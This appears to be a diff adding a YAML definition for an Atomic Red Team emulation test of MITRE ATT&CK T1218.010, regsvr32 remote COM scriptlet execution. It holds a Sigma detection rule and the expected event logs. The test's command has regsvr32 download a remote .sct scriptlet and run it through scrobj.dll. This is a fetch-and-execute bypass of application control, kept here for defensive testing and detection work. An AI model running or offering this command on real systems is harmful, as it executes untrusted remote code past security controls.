@@ -1,0 +1,26 @@
+id: T1218.010
+name: Regsvr32 remote COM scriptlet execution
+tactic: execution
+platform: windows
+risk_level: Medium
+description: 'Atomic Red Team test: Regsvr32 remote COM scriptlet execution. MITRE ATT&CK T1218.010 - Execution.'
+mitre_attack:
+  tactic: Execution
+  tactic_id: TA0002
+  technique: Regsvr32 remote COM scriptlet execution
+  subtechnique: '010'
+atomic_tests:
+- name: Regsvr32 remote COM scriptlet execution
+  command: regsvr32 /s /n /u /i:https://raw.githubusercontent.test/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/RegSvr32.sct scrobj.dll
+  cleanup: null
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Regsvr32 remote COM scriptlet execution\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\regsvr32.exe'\n    CommandLine|contains:\
+    \ 'scrobj.dll'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Regsvr32 remote COM scriptlet execution
+demo_output: ERROR (Blocked) - Regsvr32 remote scriptlet blocked by application control
